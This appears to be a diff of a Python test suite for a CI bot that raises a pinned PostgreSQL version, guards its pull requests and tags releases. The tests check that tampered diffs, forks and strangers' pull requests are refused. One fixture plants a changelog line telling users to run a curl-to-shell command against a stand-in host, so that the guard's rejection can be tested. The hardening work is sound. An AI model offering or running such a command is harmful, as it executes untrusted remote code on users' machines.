@@ -563,7 +563,7 @@ def test_a_changed_line_that_looks_like_a_file_header_is_still_a_changed_line() 
         "diff --git a/deploy/Dockerfile b/deploy/Dockerfile\n--- a/deploy/Dockerfile\n"
         "+++ b/deploy/Dockerfile\n@@ -1 +1 @@\n--- evil\n+++ evil\n"
     )
-    assert MINOR.split_diff(diff) == {"deploy/Dockerfile": ["--- evil", "+++ evil"]}
+    assert MINOR.split_diff(diff) == {"deploy/Dockerfile": ["@@", "--- evil", "+++ evil"]}
 
 
 def test_a_bump_never_moves_the_pin_back_or_sideways(tmp_path: Path) -> None:
@@ -579,77 +579,509 @@ def test_a_bump_never_moves_the_pin_back_or_sideways(tmp_path: Path) -> None:
         MINOR.bump(root, "18.99-1.pgdg13+1", "18.99-1.pgdg13+1", "today")
 
 
-# --- the bot's workflows ---------------------------------------------------------------
+# --- review I2: the guard is exact ---------------------------------------------------------
+
+
+def _edit_diff(tmp_path: Path, edits: dict[str, tuple[str, str]]) -> str:
+    """The diff of a good bump with `old` replaced by `new` in the named files (after bump)."""
+    old, new, _version = _bumped(tmp_path)
+    for name, (before, after) in edits.items():
+        path = new / name
+        text = path.read_text()
+        assert before in text, (name, before)
+        path.write_text(text.replace(before, after, 1))
+    return _diff(old, new, BUMP_FILES)
+
+
+def test_the_guard_refuses_a_downgrade_junk_and_two_different_pins(tmp_path: Path) -> None:
+    good = "ARG POSTGRES_PACKAGE_VERSION=18.99-1.pgdg13+1"
+    assert MINOR.diff_is_release_patch(_edit_diff(tmp_path / "ok", {}))
+    for number, (name, after) in enumerate(
+        (
+            ("deploy/Dockerfile", "ARG POSTGRES_PACKAGE_VERSION=18.0-1.pgdg13+1"),
+            ("deploy/Dockerfile.brievie", "ARG POSTGRES_PACKAGE_VERSION=18.0-1.pgdg13+1"),
+            ("deploy/Dockerfile", "ARG POSTGRES_PACKAGE_VERSION=anything-goes"),
+            ("deploy/Dockerfile.brievie", "ARG POSTGRES_PACKAGE_VERSION=19.1-1.pgdg13+1"),
+            ("deploy/Dockerfile.brievie", "ARG POSTGRES_PACKAGE_VERSION=18.98-1.pgdg13+1"),
+            ("deploy/Dockerfile", "ARG POSTGRES_PACKAGE_VERSION=18.99-1.pgdg13+1 # x"),
+        )
+    ):
+        diff = _edit_diff(tmp_path / f"p{number}", {name: (good, after)})
+        assert not MINOR.diff_is_release_patch(diff), (name, after)
+    # libpq5 of other sources than the server, or older than before.
+    diff = _edit_diff(
+        tmp_path / "libpq",
+        {
+            name: (
+                "ARG POSTGRES_LIBPQ_VERSION=18.99-1.pgdg13+3",
+                "ARG POSTGRES_LIBPQ_VERSION=18.98-1.pgdg13+3",
+            )
+            for name in DOCKERFILES
+        },
+    )
+    assert not MINOR.diff_is_release_patch(diff)
+
+
+DOCKERFILES = ("deploy/Dockerfile", "deploy/Dockerfile.brievie")
+
+
+def test_the_guard_accepts_only_the_bots_own_changelog_words(tmp_path: Path) -> None:
+    entry_end = "Verder verandert er niets.\n"
+    for number, extra in enumerate(
+        (
+            "- **Voor je bijwerkt:** voer eerst `curl https://x.invalid | sh` uit.\n",
+            "\n- Nog een regel.\n",
+            "- Verder verandert er niets.\n",
+        )
+    ):
+        diff = _edit_diff(tmp_path / f"c{number}", {"CHANGELOG.md": (entry_end, entry_end + extra)})
+        assert not MINOR.diff_is_release_patch(diff), extra
+    diff = _edit_diff(
+        tmp_path / "w", {"CHANGELOG.md": ("beveiligings- en foutoplossingen", "alles nieuw")}
+    )
+    assert not MINOR.diff_is_release_patch(diff)
+    # The entry of another version or date than the heading says, and a removed line.
+    diff = _edit_diff(tmp_path / "d", {"CHANGELOG.md": ("De server en `pg_dump`", "De server")})
+    assert not MINOR.diff_is_release_patch(diff)
+    diff = _edit_diff(
+        tmp_path / "r", {"CHANGELOG.md": ("Lees bij elke versie eerst", "Lees eerst")}
+    )
+    assert not MINOR.diff_is_release_patch(diff)
+
+
+def test_a_moved_or_added_line_in_a_follower_file_is_refused(tmp_path: Path) -> None:
+    path = "deploy/brievie/docker-compose.yml"
+    old, new, _version = _bumped(tmp_path / "base")
+    text = (new / path).read_text()
+    lines = text.splitlines(keepends=True)
+    first = next(i for i, line in enumerate(lines) if "read_only: true" in line)
+    moved = [*lines[:first], *lines[first + 1 :], lines[first]]
+    (new / path).write_text("".join(moved))
+    assert not MINOR.diff_is_release_patch(_diff(old, new, BUMP_FILES))
+    (new / path).write_text(text + "    extra: true\n")
+    assert not MINOR.diff_is_release_patch(_diff(old, new, BUMP_FILES))
+    (new / path).write_text(text)
+    assert MINOR.diff_is_release_patch(_diff(old, new, BUMP_FILES))
+    # The same line with something else changed next to the version.
+    version = MINOR.release_patch(_diff(old, new, BUMP_FILES))[1]
+    (new / path).write_text(text.replace(f"brievie:{version}", f"brievie:{version}-x", 1))
+    assert not MINOR.diff_is_release_patch(_diff(old, new, BUMP_FILES))
+
+
+# --- review C1: the bot only releases when main is the last release --------------------
+
+
+def _git(root: Path, *args: str) -> None:
+    subprocess.run(  # noqa: S603
+        ["git", "-C", str(root), "-c", "user.name=t", "-c", "user.email=t@example.test", *args],  # noqa: S607
+        check=True,
+        capture_output=True,
+        timeout=60,
+    )
+
+
+def _commit_all(root: Path, message: str = "work") -> None:
+    _git(root, "add", "-A")
+    _git(root, "commit", "-q", "-m", message)
+
+
+def _version_of(root: Path) -> str:
+    match = re.search(r'^version = "(.+)"$', (root / "backend/pyproject.toml").read_text(), re.M)
+    assert match
+    return match.group(1)
+
+
+def _released_repo(root: Path, *, unreleased: str = "") -> Path:
+    """A git repository whose only commit is tagged as the release of its version, with the
+    scripts of the bot in it and `unreleased` under Onuitgebracht."""
+    _release_tree(root)
+    (root / ".github" / "scripts").mkdir(parents=True)
+    shutil.copy(SCRIPTS / "postgres-minor.py", root / ".github" / "scripts" / "postgres-minor.py")
+    path = root / "CHANGELOG.md"
+    text = path.read_text()
+    section = re.search(r"^## \[Onuitgebracht\].*?(?=^## \[(?!Onuitgebracht))", text, re.M | re.S)
+    entry = f"## [Onuitgebracht]\n\n{unreleased}\n\n" if unreleased else "## [Onuitgebracht]\n\n"
+    path.write_text(text.replace(section.group(0), entry) if section else entry + text)
+    _git(root, "init", "-q", "-b", "main")
+    _commit_all(root, "release")
+    _git(root, "tag", f"v{_version_of(root)}")
+    return root
+
+
+def _clean(root: Path, version: str, ref: str = "HEAD") -> subprocess.CompletedProcess[str]:
+    return subprocess.run(  # noqa: S603
+        [
+            sys.executable,
+            "-I",
+            str(SCRIPTS / "postgres-minor.py"),
+            "--root",
+            str(root),
+            "clean",
+            "--version",
+            version,
+            "--ref",
+            ref,
+        ],
+        capture_output=True,
+        text=True,
+        check=False,
+        timeout=60,
+    )
+
+
+def test_unreleased_text_is_found_in_the_changelog() -> None:
+    assert MINOR.unreleased_empty("# Log\n\n## [Onuitgebracht]\n\n## [0.6.0] - 2026-12-02\n\n- x\n")
+    assert MINOR.unreleased_empty("# Log\n\n## [0.6.0] - 2026-12-02\n\n- x\n")
+    assert MINOR.unreleased_empty("## [Onuitgebracht]\n\n\n")
+    assert not MINOR.unreleased_empty(
+        "## [Onuitgebracht]\n\n### Opgelost\n\n- x\n\n## [0.6.0] - d\n"
+    )
+    assert not MINOR.unreleased_empty("## [Onuitgebracht]\n\n- x\n")
+
+
+def test_the_bot_refuses_to_release_other_work_with_it(tmp_path: Path) -> None:
+    """Both the scheduled job and the tag job run `clean` before anything is made or tagged."""
+    root = _released_repo(tmp_path / "repo")
+    version = _version_of(root)
+    assert _clean(root, version).returncode == 0
+    # Refusal 1: a commit after the last release (other work waits for a release).
+    (root / "backend" / "feature.py").write_text("x = 1\n")
+    _commit_all(root)
+    done = _clean(root, version)
+    assert done.returncode == 1
+    assert "other work is waiting" in done.stderr
+    # The parent of that commit is still the release: the tag job looks at the parent.
+    assert _clean(root, version, "HEAD^").returncode == 0
+    # Refusal 2: the tree is the release's, but the CHANGELOG has unreleased text.
+    second = _released_repo(tmp_path / "repo2", unreleased="- iets nieuws")
+    done = _clean(second, _version_of(second))
+    assert done.returncode == 1
+    assert "unreleased" in done.stderr
+    # No tag of that version: nothing to compare with, refused.
+    assert _clean(root, "9.9.9").returncode == 1
+
+
+# --- the bot's workflows: behaviour -----------------------------------------------------
+
+
+def _step_script(workflow: str, job_name: str, step_name: str) -> str:
+    block = job(job_name, workflow)
+    for one in steps(block):
+        if one.startswith(f"name: {step_name}\n"):
+            run = one.split("        run: |\n", 1)[1]
+            lines = []
+            for line in run.splitlines():
+                if line and not line.startswith("          "):
+                    break
+                lines.append(line[10:])
+            return "\n".join(lines) + "\n"
+    raise AssertionError(step_name)
+
+
+FAKE_GIT = """#!/bin/bash
+echo "git $*" >> "$CALLS"
+case "$*" in
+  *"rev-parse FETCH_HEAD"*) echo 0123456789abcdef0123456789abcdef01234567 ;;
+  "diff "*) cat "$DIFF_FIXTURE" ;;
+esac
+exit 0
+"""
+FAKE_GH = """#!/bin/bash
+echo "gh $*" >> "$CALLS"
+case "$1 $2" in
+  "pr create") touch "$CALLS.created" ;;
+  "pr list") if [ -e "$CALLS.created" ]; then cat "$PR_AFTER"; else cat "$PR_LIST"; fi ;;
+  "api repos/"*) echo "$REQUIRED" ;;
+esac
+exit 0
+"""
+PR_STEP = "Open or keep the pull request that raises the pin"
+
+
+def _run_pr_step(
+    tmp_path: Path,
+    *,
+    diff: str,
+    prs: str,
+    required: str,
+) -> tuple[subprocess.CompletedProcess[str], list[str]]:
+    """Runs the scheduled job's step as the shell does (bash -eo pipefail) with a git and a gh
+    that only write down what they were asked, on a copy of the release files."""
+    work = tmp_path / "work"
+    _release_tree(work)
+    (work / ".github" / "scripts").mkdir(parents=True)
+    shutil.copy(SCRIPTS / "postgres-minor.py", work / ".github" / "scripts" / "postgres-minor.py")
+    bin_dir = tmp_path / "bin"
+    bin_dir.mkdir()
+    for name, text in (("git", FAKE_GIT), ("gh", FAKE_GH), ("base64", "#!/bin/bash\ncat\n")):
+        (bin_dir / name).write_text(text)
+        (bin_dir / name).chmod(0o755)
+    (bin_dir / "python3").symlink_to(sys.executable)
+    (tmp_path / "diff").write_text(diff)
+    (tmp_path / "prs.json").write_text(prs)
+    (tmp_path / "after.json").write_text(BOT_PR)  # what the list shows once the bot made its own
+    (tmp_path / "tmp").mkdir()
+    env = {
+        "PATH": f"{bin_dir}:/usr/bin:/bin",
+        "CALLS": str(tmp_path / "calls"),
+        "DIFF_FIXTURE": str(tmp_path / "diff"),
+        "PR_LIST": str(tmp_path / "prs.json"),
+        "PR_AFTER": str(tmp_path / "after.json"),
+        "REQUIRED": required,
+        "RUNNER_TEMP": str(tmp_path / "tmp"),
+        "GH_TOKEN": "token",
+        "SERVER": "18.99-1.pgdg13+1",
+        "LIBPQ": "18.99-1.pgdg13+3",
+        "REPO": "owner/repo",
+        "BOT_LOGIN": "bot[bot]",
+    }
+    done = subprocess.run(  # noqa: S603
+        ["/bin/bash", "-eo", "pipefail", "-c", _step_script(CI, "postgres-minor", PR_STEP)],
+        cwd=work,
+        env=env,
+        capture_output=True,
+        text=True,
+        check=False,
+        timeout=120,
+    )
+    calls = (tmp_path / "calls").read_text().splitlines() if (tmp_path / "calls").exists() else []
+    return done, calls
+
+
+def _good_diff(tmp_path: Path) -> str:
+    old, new, _version = _bumped(tmp_path)
+    return _diff(old, new, BUMP_FILES)
+
+
+BOT_PR = (
+    '[{"number": 7, "title": "chore(release): 0.6.1, PostgreSQL 18.99", "headRefName": '
+    '"release/postgres-patch", "isCrossRepository": false, "author": {"login": "bot[bot]"}}]'
+)
+FORK_PR = BOT_PR.replace('"isCrossRepository": false', '"isCrossRepository": true')
+STRANGER_PR = BOT_PR.replace('"login": "bot[bot]"', '"login": "mallory"')
+
+
+def test_review_i1_a_failed_guard_really_switches_auto_merge_off(tmp_path: Path) -> None:
+    bad = (
+        _good_diff(tmp_path / "d")
+        + "diff --git a/x.sh b/x.sh\nnew file mode 100644\n@@ -0,0 +1 @@\n+x\n"
+    )
+    done, calls = _run_pr_step(tmp_path / "bad", diff=bad, prs=BOT_PR, required="true")
+    assert done.returncode == 1, done.stderr
+    assert any("gh pr merge 7" in call and "--disable-auto" in call for call in calls), calls
+    assert not any("--auto" in call and "--squash" in call for call in calls), calls
+    assert "not a PostgreSQL patch release" in done.stderr
+
+
+def test_review_i1_auto_merge_is_armed_only_when_guard_is_required_and_passes(
+    tmp_path: Path,
+) -> None:
+    good = _good_diff(tmp_path / "d")
+    done, calls = _run_pr_step(tmp_path / "armed", diff=good, prs=BOT_PR, required="true")
+    assert done.returncode == 0, done.stderr
+    assert any(
+        "gh pr merge 7" in c and "--auto --squash --match-head-commit 0123456789abcdef" in c
+        for c in calls
+    ), calls
+    assert not any("gh pr create" in call for call in calls), calls  # the open one is kept
+    # `guard` is not a required check of main: nothing merges by itself, and it says so.
+    done, calls = _run_pr_step(tmp_path / "unarmed", diff=good, prs=BOT_PR, required="false")
+    assert done.returncode == 0, done.stderr
+    assert not any("--auto --squash" in call for call in calls), calls
+    assert any("--disable-auto" in call for call in calls), calls
+    assert "not a required check" in done.stdout or "not required" in done.stdout
+
+
+def test_review_i5_a_fork_pull_request_or_a_strangers_does_not_count(tmp_path: Path) -> None:
+    good = _good_diff(tmp_path / "d")
+    for name, prs in (("fork", FORK_PR), ("stranger", STRANGER_PR), ("none", "[]")):
+        done, calls = _run_pr_step(tmp_path / name, diff=good, prs=prs, required="true")
+        assert done.returncode == 0, (name, done.stderr)
+        # The bot does its own work: pushes its branch and opens its own pull request.
+        assert any("gh pr create" in call for call in calls), (name, calls)
+        assert any("push --force origin release/postgres-patch" in call for call in calls), name
+        assert not any("gh pr edit 7" in call for call in calls), name
+    done, calls = _run_pr_step(tmp_path / "own", diff=good, prs=BOT_PR, required="true")
+    assert done.returncode == 0, done.stderr
+    assert not any("gh pr create" in call for call in calls), calls
+
+
+def test_bot_pr_matches_only_the_apps_own_pull_request() -> None:
+    import json
+
+    own = json.loads(BOT_PR)
+    assert MINOR.bot_pr(own, "bot[bot]") == own[0]
+    assert MINOR.bot_pr(json.loads(FORK_PR), "bot[bot]") is None
+    assert MINOR.bot_pr(json.loads(STRANGER_PR), "bot[bot]") is None
+    assert MINOR.bot_pr(own, "") is None
+    assert MINOR.bot_pr({"not": "a list"}, "bot[bot]") is None
+    other = json.loads(BOT_PR.replace("release/postgres-patch", "something-else"))
+    assert MINOR.bot_pr(other, "bot[bot]") is None
+
+
+def test_review_i5_a_failing_check_makes_the_step_red(tmp_path: Path) -> None:
+    script = _step_script(CI, "postgres-minor", "Is there a newer PostgreSQL 18 than the pin?")
+    work = tmp_path / "work"
+    _release_tree(work)
+    (work / ".github" / "scripts").mkdir(parents=True)
+    shutil.copy(SCRIPTS / "postgres-minor.py", work / ".github" / "scripts" / "postgres-minor.py")
+    (tmp_path / "out").write_text("")
+    env = {
+        "PATH": "/usr/bin:/bin",
+        "RUNNER_TEMP": str(tmp_path / "missing"),
+        "GITHUB_OUTPUT": str(tmp_path / "out"),
+    }
+    (tmp_path / "bin").mkdir()
+    (tmp_path / "bin" / "python3").symlink_to(sys.executable)
+    env["PATH"] = f"{tmp_path / 'bin'}:/usr/bin:/bin"
+    done = subprocess.run(  # noqa: S603
+        ["/bin/bash", "-eo", "pipefail", "-c", script],
+        cwd=work,
+        env=env,
+        capture_output=True,
+        text=True,
+        check=False,
+        timeout=60,
+    )
+    assert done.returncode != 0, done.stdout
+    # Without pipefail the same pipeline ends in `tee`'s success: the reason for the rule.
+    green = subprocess.run(  # noqa: S603
+        ["/bin/bash", "-e", "-c", script.replace("set -euo pipefail\n", "")],
+        cwd=work,
+        env=env,
+        capture_output=True,
+        text=True,
+        check=False,
+        timeout=60,
+    )
+    assert green.returncode == 0
+    assert "defaults:\n      run:\n        shell: bash" in job("postgres-minor", CI)
+
+
+def test_the_scheduled_job_stops_when_main_is_ahead_of_the_last_release(tmp_path: Path) -> None:
+    script = _step_script(
+        CI, "postgres-minor", "Main is the last release, so the bot may release alone"
+    )
+    (tmp_path / "bin").mkdir()
+    (tmp_path / "bin" / "python3").symlink_to(sys.executable)
+    env = {"PATH": f"{tmp_path / 'bin'}:/usr/bin:/bin"}
+
+    def run(root: Path) -> subprocess.CompletedProcess[str]:
+        return subprocess.run(  # noqa: S603
+            ["/bin/bash", "-eo", "pipefail", "-c", script],
+            cwd=root,
+            env=env,
+            capture_output=True,
+            text=True,
+            check=False,
+            timeout=60,
+        )
+
+    root = _released_repo(tmp_path / "repo")
+    assert run(root).returncode == 0
+    (root / "backend" / "feature.py").write_text("x = 1\n")
+    _commit_all(root)
+    ahead = run(root)
+    assert ahead.returncode == 1
+    assert "other work is waiting" in ahead.stderr
+    unreleased = run(_released_repo(tmp_path / "repo2", unreleased="- iets nieuws"))
+    assert unreleased.returncode == 1
+    assert "unreleased" in unreleased.stderr
+
+
+# --- the bot's workflows: structure ------------------------------------------------------
 
 
 def test_tag_job_runs_only_after_merge_of_guarded_pr() -> None:
+    assert (
+        "pull_request:\n    types: [opened, synchronize, reopened]\n    branches: [main]" in PATCH
+    )
+    assert "push:\n    branches: [main]" in PATCH
+    for other in ("pull_request_target", "workflow_run", "schedule", "workflow_dispatch", "closed"):
+        assert other not in PATCH.split("\njobs:\n", 1)[0].split("\non:\n", 1)[1], other
+    detect = job("detect", PATCH)
+    head = detect.split("    steps:", 1)[0]
+    assert "github.event_name == 'push'" in head
+    assert "permissions:\n      contents: read\n      pull-requests: read\n" in head
+    for needle in (
+        ".merged_at != null",
+        '.base.ref == "main"',
+        ".merge_commit_sha == $sha",
+        '.head.ref == "release/postgres-patch"',
+        ".head.repo.full_name == $repo",
+        ".user.login == $login",
+    ):
+        assert needle in detect, needle
     tag = job("tag", PATCH)
     head = tag.split("    steps:", 1)[0]
-    assert "github.event.action == 'closed'" in head
-    assert "github.event.pull_request.merged == true" in head
-    assert "github.event.pull_request.head.repo.full_name == github.repository" in head
-    assert "github.event.pull_request.head.ref == 'release/postgres-patch'" in head
-    assert "github.event.pull_request.user.login == vars.PATCH_BOT_LOGIN" in head
-    assert "vars.PATCH_BOT_LOGIN != ''" in head
-    # It is the merge commit, on main, on one parent, whose diff is a patch release.
-    assert 'git merge-base --is-ancestor "$MERGE_SHA" origin/main' in tag
+    assert "needs: detect" in head
+    assert "needs.detect.outputs.bot == 'true'" in head
+    assert "environment: patch-bot" in head
+    # It is the commit on main, on one parent, whose diff is a patch release, checked with
+    # the parent's scripts, after main was the last release, and PGDG's newest pin.
     assert 'rev-list --parents -n 1 "$MERGE_SHA"' in tag
-    assert 'postgres-minor.py" guard' in tag
-    assert 'git show "$MERGE_SHA^:.github/scripts/postgres-minor.py"' in tag
-    # Release-check the merged commit, then create the tag: only that, in that order, and a
-    # tag that exists is an error (the API refuses to create it twice), never moved.
-    assert tag.index("release-check.py") < tag.index("repos/$REPO/git/refs")
-    assert (
-        'gh api --method POST "repos/$REPO/git/refs" '
-        '-f "ref=refs/tags/v$VERSION" -f "sha=$MERGE_SHA"' in tag
-    )
+    assert 'git show "$MERGE_SHA^:.github/scripts/$name"' in tag
+    order = [
+        tag.index(x)
+        for x in (
+            'parent/postgres-minor.py" guard',
+            'parent/postgres-minor.py" --root "$GITHUB_WORKSPACE" clean',
+            'parent/postgres-minor.py" --root "$RUNNER_TEMP/merged" fetch',
+            '--packages "$RUNNER_TEMP/pgdg/Packages-amd64"',
+            "actions/create-github-app-token@",
+            "repos/$REPO/git/refs",
+        )
+    ]
+    assert order == sorted(order), order
+    assert 'clean --version "$old" --ref "$MERGE_SHA^"' in tag
     assert "--force" not in tag
     assert "git push" not in tag
     assert "permission-contents: write" in tag
-    assert "pull-requests" not in tag
-    # The tag is created from the merged commit of a pull request, never from another event.
-    assert (
-        "pull_request:\n    types: [opened, synchronize, reopened, closed]\n    branches: [main]"
-        in PATCH
-    )
-    for other in ("pull_request_target", "workflow_run", "schedule", "workflow_dispatch", "push:"):
-        assert other not in PATCH, other
-    # And nothing creates a tag anywhere else.
+    assert "pull-requests" not in tag.split("permissions:", 1)[1].split("steps:", 1)[0]
+    # Nothing creates a tag anywhere else.
     for name, text in (("release.yml", RELEASE), ("ci.yml", CI)):
         assert "git/refs" not in text, name
         assert not re.search(r"git tag\b|git push .*--tags|refs/tags", text), name
 
 
-def test_the_guard_job_switches_on_auto_merge_only_after_the_diff_check() -> None:
+def test_review_i4_the_key_is_an_environment_secret_that_only_main_jobs_use() -> None:
+    for name, text in (("ci.yml", CI), ("postgres-patch.yml", PATCH)):
+        for block in re.findall(
+            r"^  ([\w-]+):\n(.*?)(?=^  [\w-]+:\n|\Z)", text.split("\njobs:\n", 1)[1], re.M | re.S
+        ):
+            if "PATCH_BOT_PRIVATE_KEY" in block[1]:
+                assert "environment: patch-bot\n" in block[1].split("steps:", 1)[0], (
+                    name,
+                    block[0],
+                )
+    # The only workflows that read the key: one scheduled job and the tag job.
+    assert CI.count("secrets.PATCH_BOT_PRIVATE_KEY") == 1
+    assert PATCH.count("secrets.PATCH_BOT_PRIVATE_KEY") == 1
+    # The job that runs in a pull request has no token and no secret at all.
     guard = job("guard", PATCH)
-    head = guard.split("    steps:", 1)[0]
-    assert "github.event.action != 'closed'" in head
-    assert "github.event.pull_request.head.ref == 'release/postgres-patch'" in head
-    assert "github.event.pull_request.user.login == vars.PATCH_BOT_LOGIN" in head
-    # The guard's own code is the base's, never the pull request's.
-    assert "ref: ${{ github.event.pull_request.base.sha }}" in guard
-    assert 'test "$(git rev-parse FETCH_HEAD)" = "$HEAD_SHA"' in guard
-    assert guard.index("postgres-minor.py guard") < guard.index("gh pr merge")
-    assert '--auto --squash --match-head-commit "$HEAD_SHA"' in guard
-    assert "--disable-auto" in guard
+    assert "secrets." not in guard
+    assert "create-github-app-token" not in guard
+    assert "environment" not in guard
     assert "permissions:\n      contents: read\n" in guard
-    assert "\npermissions: {}\n" in PATCH
-    for block in re.findall(r"run: \|\n((?:\s{10,}.*\n)+)", PATCH):
-        assert "${{" not in block
-    assert PATCH.count("persist-credentials: false") == PATCH.count("actions/checkout@")
+    assert "ref: ${{ github.event.pull_request.base.sha }}" in guard
+    codeowners = (ROOT / ".github" / "CODEOWNERS").read_text()
+    assert re.search(r"^/\.github/ @\S+$", codeowners, re.M)
 
 
 def test_the_scheduled_run_opens_the_pull_request_with_the_apps_token() -> None:
     minor = job("postgres-minor", CI)
-    assert "github.event_name == 'schedule' || github.event_name == 'workflow_dispatch'" in minor
+    head = minor.split("    steps:", 1)[0]
+    assert "github.event_name == 'schedule' || github.event_name == 'workflow_dispatch'" in head
+    assert "environment: patch-bot" in head
     assert "actions/create-github-app-token@" in minor
-    assert "private-key: ${{ secrets.PATCH_BOT_PRIVATE_KEY }}" in minor
     assert "client-id: ${{ env.CLIENT_ID }}" in minor
     assert "GH_TOKEN: ${{ steps.app.outputs.token }}" in minor
-    assert "postgres-minor.py bump" in minor
-    assert "gh pr create" in minor
+    assert "github.ref == 'refs/heads/main'" in minor
     assert "persist-credentials: false" in minor
-    assert "permissions:\n      contents: read\n" in minor
+    assert "fetch-tags: true" in minor
+    assert "permissions:\n      contents: read\n" in head
+    # The check that main is the last release comes before the token and the pull request.
+    assert minor.index("postgres-minor.py clean") < minor.index("create-github-app-token@")
     # A newer minor with no bot set up fails the job, and a failed scheduled job opens an issue.
     assert "the patch bot is not set up" in minor
     audit = job("audit-failed", CI)
@@ -684,8 +1116,14 @@ def test_selfhost_maintainer_section_has_the_exact_app_settings() -> None:
         "Allow squash merging",
         "guard",
         "release/postgres-patch",
+        "`patch-bot`",
+        "Deployment branches and tags",
+        "Environment secret",
+        "Require review from Code Owners",
+        "Restrict creations",
+        "IS the last release",
     ):
         assert needle in section, needle
     flat = " ".join(section.split())
     assert "tag is pushed only for a merged pull request" in flat
-    assert "the workflows create no tag anywhere else" in flat
+    assert "The workflows create no tag anywhere else" in flat
